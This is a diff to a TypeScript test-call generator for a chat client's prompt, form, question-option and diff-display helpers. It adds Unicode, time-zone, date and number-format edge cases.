+      options: [{ label: "Approve", description: "" }],
+      multi_select: false,
+      allow_free_text: false,
+    })),
+  });
+  const once = [
+    ...[plan, `${plan}\n\nPlan`, "value", "Value", "Approve", "", "1. The table"].map((q) => [
+      plan,
+      q,
+    ]),
+    ...[
+      "Claude needs your input",
+      "Oh My Pi needs your input",
+      "Answer 1 questions",
+      " \n",
+      "",
+    ].map((message) => [message, "value"]),
+    ...[
+      ["value", "value"],
+      ["value", "value of it"],
+      ["Oh My Pi needs your input", plan],
+      ["Cafe\u0301", "Caf\u00e9?"],
+      ["Keep\u202e it?", "Keep\u202e it? Now?"],
+    ],
+  ];
   const answers = [
     { type: "confirm", yes: true },
     { type: "confirm", yes: false },
     { type: "input", text: "blue" },
+    { type: "input", text: "\u200fblue" },
+    // Nothing but space is no answer, what stands between spaces is, as it was typed.
+    ...["", " \n", "\u00a0\ufeff\u2003\t", "\u0085", "\u200b", " two\n lines "].map((text) => ({
+      type: "input",
+      text,
+    })),
     { type: "select", index: 1 },
     { type: "select", index: 5 },
     { type: "select", index: -1 },
@@ -3121,6 +4437,18 @@ function presentCalls(): void {
       ],
     },
     { type: "questions", answers: [] },
+    {
+      type: "questions",
+      answers: [
+        { question_id: "q1", selected: [0], text: " " },
+        { question_id: "q2", selected: [], text: "" },
+        { question_id: "q3", selected: [], text: " as typed " },
+      ],
+    },
+    {
+      type: "questions",
+      answers: ["q1", "q2", "q3"].map((question_id) => ({ question_id, selected: [], text: "\n" })),
+    },
     { type: "form", accept: false, values: [] },
     { type: "form", accept: true, values: [] },
     {
@@ -3135,17 +4463,200 @@ function presentCalls(): void {
         { id: "other", value: { type: "choices", selected: [0] } },
       ],
     },
+    {
+      type: "form",
+      accept: true,
+      values: [
+        { id: "count", value: { type: "number", number: null } },
+        { id: "ok", value: { type: "boolean", value: false } },
+        { id: "tags", value: { type: "choices", selected: [] } },
+      ],
+    },
+    // A part that was left empty is no part of what was answered.
+    ...["Ada", " ", ""].map((text) => ({
+      type: "form",
+      accept: true,
+      values: [
+        { id: "name", value: { type: "text", text } },
+        { id: "tags", value: { type: "choices", selected: [] } },
+      ],
+    })),
+    { type: "form", accept: false, values: [{ id: "name", value: { type: "text", text: "Ada" } }] },
   ];
-  for (const answer of answers) {
-    for (const prompt of [select, confirm, link, questionsPrompt, formPrompt]) {
-      r.call("answerLabel", present.answerLabel, answer, prompt);
-    }
+  const plain = [select, hidden, confirm, input, notify];
+  for (const prompt of [...plain, link, theirLink, questionsPrompt, bare, formPrompt]) {
+    r.call("settledQuestion", present.settledQuestion, prompt, null);
+    for (const by of ["user", "agent"])
+      r.call("settledQuestion", present.settledQuestion, prompt, { answer: null, by });
+    for (const answer of answers)
+      r.call("settledQuestion", present.settledQuestion, prompt, { answer, by: "user" });
   }
-  for (const by of ["user", "agent", "system", "turn", "auto", "other"]) {
-    for (const answer of [null, { type: "select", index: 1 }]) {
-      r.call("questionResolutionLabel", present.questionResolutionLabel, { answer, by }, select);
-    }
-  }
+  for (const by of ["system", "turn", "auto", "other"])
+    for (const answer of [null, { type: "select", index: 1 }])
+      r.call("settledQuestion", present.settledQuestion, select, { answer, by });
+  for (const prompt of over)
+    for (const answer of [null, answers.find((item) => item.type === "questions")])
+      r.call("settledQuestion", present.settledQuestion, prompt, { answer, by: "user" });
+  const approved = [{ question_id: "value", selected: [0], text: null }];
+  for (const [message = "", question = ""] of once)
+    for (const more of [0, 1])
+      for (const answer of [null, { type: "questions", answers: approved }])
+        r.call(
+          "settledQuestion",
+          present.settledQuestion,
+          alone(message, question, "value", "", more),
+          { answer, by: "user" },
+        );
+  // Its short name stands for it where it has no words, and what nobody would see is no id.
+  for (const [question = "", id = "", header = ""] of [
+    ["", "value", "value"],
+    ["", "", ""],
+    ["v\u202e", "v\u202e", "Short"],
+  ])
+    r.call("settledQuestion", present.settledQuestion, alone(plan, question, id, header, 0), null);
+  // Left empty, by the person and by somebody else.
+  const empty = [
+    [input, { type: "input", text: " " }],
+    [questionsPrompt, { type: "questions", answers: [] }],
+    [formPrompt, { type: "form", accept: true, values: [] }],
+    // A choice without a word on it.
+    [
+      { ...select, options: [""] },
+      { type: "select", index: 0 },
+    ],
+    [
+      { ...questionsPrompt, questions: [{ ...questionsPrompt.questions[0], options: [nameless] }] },
+      { type: "questions", answers: [{ question_id: "q1", selected: [0], text: null }] },
+    ],
+    [
+      { ...questionsPrompt, questions: [{ ...questionsPrompt.questions[0], options: [nameless] }] },
+      { type: "questions", answers: [{ question_id: "q1", selected: [0, 0], text: null }] },
+    ],
+  ];
+  for (const [prompt, answer] of empty)
+    for (const by of ["user", "auto", "agent", "turn", "system", "other"])
+      r.call("settledQuestion", present.settledQuestion, prompt, { answer, by });
+  // An answer of one's own is part of its group's, in place of the choice that stands for it.
+  const field = (id: string, label: string, kind: Record<string, unknown>) => ({
+    ...{ id, label, description: null, required: false },
+    kind,
+  });
+  const words = (format: string | null = null) => ({
+    ...{ type: "text", format, min_length: null, max_length: null, default: null },
+  });
+  const group = (multiple: boolean, ...options: string[]) => ({
+    ...{ type: "choice", options, multiple, min_items: null, max_items: null, default: [] },
+  });
+  const sent = (...values: (readonly [id: string, value: Record<string, unknown>])[]) => ({
+    ...{ type: "form", accept: true },
+    values: values.map(([id, value]) => ({ id, value })),
+  });
+  const chosen = (...selected: number[]) => ({ type: "choices", selected });
+  const wrote = (text: string) => ({ type: "text", text });
+  const settledForm = (fields: unknown[], ...given: unknown[]) => {
+    for (const answer of given)
+      r.call(
+        "settledQuestion",
+        present.settledQuestion,
+        { type: "form", message: "Fill", source: null, fields },
+        { answer, by: "user" },
+      );
+  };
+  for (const multiple of [false, true])
+    settledForm(
+      [
+        field("db", "Which?", group(multiple, "Postgres", "SQLite", "Other")),
+        field("db__other", "Other answer", words()),
+        field("why", "Why?", words()),
+      ],
+      ...[
+        null,
+        sent(),
+        { ...sent(["db", chosen(2)], ["db__other", wrote("Mine")]), accept: false },
+      ],
+      ...[sent(["db", chosen(0)]), sent(["db", chosen(2)]), sent(["db__other", wrote("Mine")])],
+      ...[sent(["db", chosen(2)], ["db__other", wrote("Mine")]), sent(["why", wrote("So")])],
+      ...[sent(["db", chosen(2, 0, 9)], ["db__other", wrote(" My own \n")], ["why", wrote("So")])],
+      ...[sent(["db", chosen(1)], ["db__other", wrote(" \n")]), sent(["db", chosen()])],
+      ...[sent(["db__other", wrote("Mine")], ["db", chosen(2)], ["db__other", wrote("Later")])],
+    );
+  // It is found by its name and Ghost's words for it, and stands beside the group where it is neither.
+  for (const [id, label, options, more] of [
+    ["db__other", "Other answer", ["A", "OTHER"], []],
+    ["db__other__", "Other answer", ["Other", "other"], []],
+    ["db__other_", "Other answer", ["A", "Other"], [field("db__other", "Other", words())]],
+    ["db__other", "Other answers", ["A", "Other"], []],
+    ["db__others", "Other answer", ["A", "Other"], []],
+    ["db__other_2", "Other answer", ["A", "Other"], []],
+    ["db_other", "Other answer", ["A", "Other"], []],
+    ["x__other", "Other answer", ["A", "Other"], []],
+    ["db__other", "Other answer", ["A", "Other "], []],
+    ["db__other", "Other answer", ["A", "Another"], []],
+    ["db__other", "Other answer", [], []],
+  ] as const)
+    settledForm(
+      [...more, field(id, label, words()), field("db", "Which?", group(false, ...options))],
+      sent(["db", chosen(1)], [id, wrote("Mine")]),
+      sent(["db", chosen(0)], ["db__other", wrote("Its own")]),
+    );
+  settledForm(
+    [
+      ...[field("a", "First?", group(false, "Other")), field("b", "Second?", group(true, "Other"))],
+      ...[field("b__other", "Other answer", words()), field("a__other", "Other answer", words())],
+      field("c__other", "Other answer", { type: "boolean", default: null }),
+      field("c", "Third?", group(false, "Other")),
+      field("d__other", "Other answer", group(false, "Other")),
+      field("d", "Fourth?", group(false, "Other")),
+    ],
+    sent(["b__other", wrote("Two")], ["a__other", wrote("One")], ["c", chosen(0)]),
+  );
+  // A day and a moment as they are read, wherever the person is.
+  const when = [
+    field("day", "Which day?", words("date")),
+    field("at", "When?", words("date_time")),
+  ];
+  const plainly = [field("day", "Which day?", words()), field("at", "When?", words("email"))];
+  const inZoneOf = (zone: string, fields: unknown[], day: string, at: string) =>
+    r.call(
+      "settledQuestion",
+      (prompt: unknown, resolution: unknown, z: string) =>
+        inZone(z, () => present.settledQuestion(prompt, resolution)),
+      { type: "form", message: "Fill", source: null, fields },
+      { answer: sent(["day", wrote(day)], ["at", wrote(at)]), by: "user" },
+      zone,
+    );
+  for (const zone of ["UTC", "America/New_York", "Asia/Kolkata", "Pacific/Chatham"])
+    for (const at of [
+      "2026-12-26T14:30:00.000Z",
+      "2026-07-01T04:05:00.000Z",
+      "2026-12-31T23:59:59Z",
+    ])
+      inZoneOf(zone, when, "2026-12-26", at);
+  for (const [day, at] of [
+    ["2026-01-05", "2026-12-26T00:00:00Z"],
+    ["2026-13-01", "2026-12-26T12:00:00Z"],
+    ["2026-00-10", "2026-12-26T11:59:59Z"],
+    ["2026-02-30", "2026-12-26"],
+    ["0099-10-31", "0099-10-31T10:00:00Z"],
+    ["2026-1-01", "tomorrow"],
+    [" 2026-12-26", " "],
+    ["2026-12-26\n", "+010000-01-01T00:00:00Z"],
+    ["2026-12-26T09:05", "2026-12-26T09:05"],
+    ["2026-12-26T9:05", "2026-12-26T09:05:00+02:00"],
+    ["2026-12-26T09:05:00", "T09:05:00"],
+    ["2026/12/26", "2026-13-26T09:05:00Z"],
+    ["\uff12\uff10\uff12\uff16-12-26", ""],
+    ["2026-12-2", "-000001-01-01T00:00:00Z"],
+  ])
+    for (const fields of [when, plainly]) inZoneOf("UTC", fields, day, at);
+  // An address is read as it was while it waited.
+  for (const url of ["https://ships.example.com/\u202eni", "https://a.b/\u200b?q=\u00ad", ""])
+    r.call(
+      "settledQuestion",
+      present.settledQuestion,
+      { ...link, url },
+      { answer: null, by: "user" },
+    );
   const kinds = [
     "agent_unavailable",
     "folder_missing",
@@ -3414,6 +4925,66 @@ function questionsCalls(): void {
     [multiple],
     new Map([[multiple.id, { selected: [1, 0], text: "x" }]]),
   );
+  // questions.test.ts: "None of these" stands by itself
+  for (const label of [
+    ...["None of these", "none", "None.", "Neither", "NEITHER of THEM", "none of those."],
+    ...["None of the above", "None of the above (Recommended)", "None. (recommended)"],
+    ...["None at all", "neither at all.", "None for now", "None for now (recommended)"],
+    ...[
+      " None of these\n",
+      "\u00a0None\ufeff",
+      "None\u0085",
+      "none-ls",
+      "None of the tests may fail",
+    ],
+    ...["No", "", "Nonebot", "None of", "None of the", "None  of these", "None of these.."],
+    ...[
+      "None at all of these",
+      "None for now at all",
+      "None at",
+      "None for",
+      "at all",
+      "Not at all",
+    ],
+    ...[
+      "None (recommended).",
+      "None of these(recommended)",
+      "of these",
+      "(recommended)",
+      "All or none",
+    ],
+  ])
+    r.call("saysNone", questions.saysNone, label);
+  const several = {
+    ...multiple,
+    options: ["Lint", "None of these", "Test", "Neither"].map((label) => ({
+      label,
+      description: "",
+    })),
+  };
+  for (const start of [
+    ...[empty, { selected: [], text: "More" }, { selected: [0, 2], text: "More" }],
+    ...[
+      { selected: [1], text: "" },
+      { selected: [1], text: "More" },
+      { selected: [3, 0, 1], text: "" },
+      { selected: [7, 1], text: "" },
+    ],
+  ]) {
+    for (const index of [0, 1, 2, 3])
+      r.call("chooseQuestionOption", questions.chooseQuestionOption, several, start, index);
+    for (const typed of ["Other", " \n", ""])
+      r.call("writeQuestionText", questions.writeQuestionText, several, start, typed);
+  }
+  const alone = { ...several, multi_select: false };
+  r.call(
+    "chooseQuestionOption",
+    questions.chooseQuestionOption,
+    alone,
+    { selected: [0], text: "" },
+    1,
+  );
+  r.call("writeQuestionText", questions.writeQuestionText, alone, { selected: [1], text: "" }, " ");
   callsCase(
     "questions",
     "chat/questions.ts: grouped question input (questions.test.ts and more).",
@@ -3523,7 +5094,82 @@ function formsCalls(): void {
     1,
   );
   r.call("pickChoice", forms.pickChoice, text("t", false), both, 1);
+  // forms.test.ts: an answer of one's own beside a group of choices, one change after the other.
+  const choiceOf = (multiple: boolean, start: number[], ...options: string[]) => ({
+    ...tags,
+    id: "db",
+    kind: { ...tags.kind, options, multiple, max_items: null, default: start },
+  });
+  const own = { ...text("db__other", false), label: "Other answer" };
+  const chosen = (...selected: number[]) => ["db", { kind: "choices", selected }] as const;
+  const typed = (words: string, id = own.id) => [id, { kind: "text", text: words }] as const;
+  const changes = (all: unknown[], ...each: (readonly [id: string, draft: unknown])[]) => {
+    let drafts = forms.initialDrafts(all);
+    for (const [id, draft] of each)
+      drafts = r.call("changeField", forms.changeField, all, drafts, id, draft);
+  };
+  const one = [choiceOf(false, [0], "Postgres", "SQLite", "Other"), own, text("why", false)];
+  changes(one, typed("M"), typed("My"), typed(""), typed(" "), typed("My"), chosen(1), chosen(2));
+  // Without its words what stood there is back: the agent's choice, the person's own, or "Other" itself.
+  changes(one, chosen(1), typed("M"), typed("My"), typed(""));
+  changes(one, typed("My"), chosen(1), typed("No"), typed(" "));
+  changes(one, chosen(2), typed(" "), typed(""), chosen());
+  changes(one, chosen(2), typed("My"), typed(""));
+  changes(one, typed("My"), chosen(2), typed(""));
+  changes(one, typed("So", "why"), typed("My"), typed("", "why"), typed("My", "nobody"));
+  const lower = [own, choiceOf(false, [], "A", "other")];
+  changes(lower, typed("My"), typed(""), typed("\u200b"), typed("\u00a0\n"));
+  const several = [choiceOf(true, [0], "Home", "Shop", "Other", "None"), own];
+  changes(several, typed("Garage"), chosen(0, 2, 1), chosen(0), typed("Garage"), typed(""));
+  changes(several, chosen(1), typed("Garage"), typed(""));
+  changes(several, chosen(3), typed("Garage"), chosen(3), typed("Garage"), chosen());
+  changes(several, typed("Garage"), chosen(0, 2, 1), typed(""));
+  changes(several, typed("Garage"), chosen(2), typed(""));
+  changes(several, chosen(0, 2), typed("Garage"), typed(""));
+  changes(several, chosen(2), typed("Garage"), chosen(2, 1), typed(""));
+  changes(several, chosen(3), typed("Garage"), typed(""));
+  const choices = choiceOf(false, [0], "A", "Other");
+  const more = { ...own, id: "db__other__" };
+  changes([choices, text("db__other", false), more], typed("B", more.id), typed("B"));
+  for (const [first, second] of [
+    [choices, { ...own, id: "db__others" }],
+    [choices, { ...own, id: "x__other" }],
+    [choices, { ...choices, id: own.id, label: own.label }],
+    [choiceOf(false, [0], "A", "B"), own],
+    [text("db", false), own],
+  ])
+    changes([first, second], typed("B", second?.id));
+  // Drafts that are not there, one of another kind than its field, and words that nothing stands for.
+  for (const drafts of [
+    [],
+    [["db", typed("words")[1]]],
+    [["db__other", chosen(1)[1]]],
+    [chosen(1), typed("Words")],
+    // The words are gone without a word of it, and what was chosen until then is nothing.
+    [["db", { ...chosen(2)[1], before: [0] }]],
+    [["db", { ...chosen(2)[1], before: [] }], typed("Words")],
+    [["db", { ...chosen(1)[1], before: [0] }], typed("Words")],
+  ])
+    for (const change of [typed("My"), typed(""), chosen(2), chosen(0)])
+      r.call("changeField", forms.changeField, one, new Map(drafts), ...change);
+  const noneOf = {
+    ...tags,
+    kind: { ...tags.kind, options: ["Lint", "None of these", "Test"], default: [] },
+  };
+  for (const selected of [[], [2, 0], [1]])
+    for (const index of [0, 1, 2])
+      r.call("pickChoice", forms.pickChoice, noneOf, { kind: "choices", selected }, index);
   zoned("formAnswer", forms.formAnswer, "UTC", [tags], draftsOf([["tags", both]]));
+  // An optional group that nothing is chosen of is left out, whatever its least number.
+  for (const required of [false, true])
+    for (const selected of [[], [1], [1, 2], [0, 1, 2]])
+      zoned(
+        "fieldAnswer",
+        forms.fieldAnswer,
+        "UTC",
+        { ...tags, required, kind: { ...tags.kind, min_items: 2, default: [0, 1] } },
+        { kind: "choices", selected },
+      );
   for (const [format, good, bad] of [
     ["email", "ops@example.com", "ops@example"],
     ["uri", "https://example.com/x", "example.com"],
@@ -3621,6 +5267,18 @@ function formsCalls(): void {
     for (const moment of moments) {
       zoned("fieldAnswer", forms.fieldAnswer, zone, when, { kind: "text", text: moment });
     }
+    // The server's own moment keeps its seconds where it is left alone.
+    for (const its of ["2026-11-05T08:30:15.250Z", "2026-11-01T05:30:59Z", "soon", ""])
+      for (const [format, zoneOfIt] of [
+        ["date_time", zone],
+        ["date_time", "UTC"],
+        [null, zone],
+      ] as const) {
+        const given = text("when", true, { format, default: its });
+        const left = inZone(zoneOfIt, () => forms.localDateTime(its));
+        for (const moment of [left, "2026-11-06T09:00"])
+          zoned("fieldAnswer", forms.fieldAnswer, zone, given, { kind: "text", text: moment });
+      }
   }
   const number = (extra: Record<string, unknown> = {}) => ({
     id: "n",
@@ -3656,6 +5314,11 @@ function formsCalls(): void {
     "12abc",
     "",
     " ",
+    // forms.test.ts: reads a comma where it can part only the decimals
+    ...["1,5", " -0,25 ", "0,125", ",5", "5,", "1,5e3", "0x1,8", ","],
+    ...["1,500", "+12,345,678", "-999,000", " 1,500\u00a0", "0,500", "1000,000"],
+    ...["1,50", "1,5000", "1,,500", "1,500,", "1,500,00", "1,5,0", "1.500,5", "1,500.5", "1 000"],
+    ...["+-1,500", "++1,500", "1,5a0", "\u0661,500", "+,500", "+"],
   ]) {
     zoned("fieldAnswer", forms.fieldAnswer, "UTC", number(), { kind: "text", text: value });
     zoned(
@@ -3666,6 +5329,12 @@ function formsCalls(): void {
       { kind: "text", text: value },
     );
   }
+  // forms.test.ts: says how to write a number whose comma can mean two
+  for (const label of ["How much?", "Rate"])
+    for (const typed of ["1,500", "1,5,0"]) {
+      const draft = { kind: "text", text: typed };
+      zoned("fieldAnswer", forms.fieldAnswer, "UTC", { ...number(), label }, draft);
+    }
   zoned("initialDrafts", forms.initialDrafts, "UTC", [
     number({ default: 0.1 }),
     { ...number({ default: 1e21 }), id: "big" },
@@ -3736,6 +5405,46 @@ function formsCalls(): void {
     ]) {
       zoned("fieldAnswer", forms.fieldAnswer, "UTC", field, value);
     }
+  }
+  // A mistake calls its field by its name, and a question is none.
+  for (const label of [
+    "Anything else?",
+    "Ready!",
+    "Say it.",
+    "Name: ",
+    "Name:\u00a0\n",
+    "Is it? Yes",
+    "",
+    " ",
+    "\uff1f",
+  ]) {
+    zoned("fieldAnswer", forms.fieldAnswer, "UTC", { ...text("q", true), label }, undefined);
+    zoned(
+      "fieldAnswer",
+      forms.fieldAnswer,
+      "UTC",
+      { ...lengths, label },
+      { kind: "text", text: "a" },
+    );
+    zoned(
+      "fieldAnswer",
+      forms.fieldAnswer,
+      "UTC",
+      { ...number({ integer: true }), label },
+      { kind: "text", text: "1.5" },
+    );
+    for (const field of [
+      choice(false, true, null, null),
+      choice(true, false, 2, null),
+      choice(true, false, null, 1),
+    ])
+      zoned(
+        "fieldAnswer",
+        forms.fieldAnswer,
+        "UTC",
+        { ...field, label },
+        { kind: "choices", selected: field.kind.max_items === 1 ? [0, 1] : [] },
+      );
   }
   callsCase(
     "forms",
@@ -3862,6 +5571,67 @@ function diffCalls(): void {
   }
   for (const text of ["", "a\n", "a\n\n", "a\nb", "\n", "\r\n", "a\r\nb", "\n\n"])
     r.call("splitLines", diff.splitLines, text);
+  const unseen = (old: string | null, next: string) =>
+    r.call("unseenChange", diff.unseenChange, old, next);
+  // The pairs of diff.test.ts and render.rs (crates/ghost-remote).
+  for (const [old, next] of [
+    ...[
+      ["}", "}\n"],
+      ["a\n", "a"],
+      ["a\r\nb\r\n", "a\nb\n"],
+      ["a\nb\n", "a\r\nb\n"],
+    ],
+    ...[
+      ["a\r", "a"],
+      ["\n", "\r\n"],
+      ["", "\n"],
+      [" ", ""],
+      ["a\n\n", "a\n"],
+      ["a b", "a\nb"],
+    ],
+    ...[
+      ["a\tb", "a    b"],
+      ["a", " a"],
+      ["a\r\r\n", "a\r\n"],
+      ["a\u00a0b\u0085c", "a b c"],
+    ],
+    ...[
+      [null, ""],
+      [null, "\n"],
+      ["", ""],
+      ["a\n", "a\n"],
+      ["a", "b\n"],
+      ["a b", "ab"],
+    ],
+    ...[
+      ["a b", "b a"],
+      ["a\u200bb", "ab"],
+      ["\ufeffa", "a"],
+      ["\u00e9", "e\u0301"],
+    ],
+  ] as [string | null, string][])
+    unseen(old, next);
+  const spaces = [
+    ..."ab \n\r\t",
+    "\r\n",
+    "\u00a0",
+    "\u0085",
+    "\u2028",
+    "\u180e",
+    "\u3000",
+    "\u200b",
+  ];
+  const some = () =>
+    Array.from(
+      { length: Math.floor(fuzz() * 6) },
+      () => spaces[Math.floor(fuzz() * spaces.length)],
+    );
+  for (let i = 0; i < 200; i += 1) {
+    const from = some();
+    // Mostly the same words, further apart or closer together.
+    const to = fuzz() < 0.2 ? some() : from.flatMap((c) => (/\s/.test(c ?? "") ? some() : [c]));
+    unseen(from.join(""), to.join(""));
+  }
   const file = (edits: Record<number, string>, length = 30) => {
     const lines = Array.from({ length }, (_, index) => `l${index + 1}`);
     return diff.numberLines(
@@ -3921,6 +5691,7 @@ memoryCalls();
 taskCalls();
 transcriptCalls();
 toolWordsCalls();
+askedCalls();
 toolDetailsCalls();
 workFoldCalls();
 presentCalls();
